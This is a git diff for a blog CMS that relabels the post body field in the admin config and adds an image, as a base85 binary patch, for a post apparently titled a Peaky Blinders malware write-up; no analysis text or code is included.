@@ -1,0 +1,2480 @@
+diff --git a/public/admin/config.yml b/public/admin/config.yml
+index f647e4f..ffec79d 100644
+--- a/public/admin/config.yml
++++ b/public/admin/config.yml
+@@ -25,4 +25,4 @@ collections:
+       - { label: "Cover image", name: "image", widget: "image", required: false }
+       - { label: "Draft", name: "draft", widget: "boolean", default: false }
+       - { label: "Comments", name: "comment", widget: "hidden", default: false }
+-      - { label: "Body", name: "body", widget: "markdown" }
++      - { label: "Body (write the full write-up here, no external links)", name: "body", widget: "markdown" }
+diff --git a/public/assets/images/posts/peakyblinders-malware-writeup/img1.png b/public/assets/images/posts/peakyblinders-malware-writeup/img1.png
+new file mode 100644
+index 0000000000000000000000000000000000000000..c82cea84fae73aa7f53e080a50c2eff3054a6487
+GIT binary patch
+literal 59691
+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
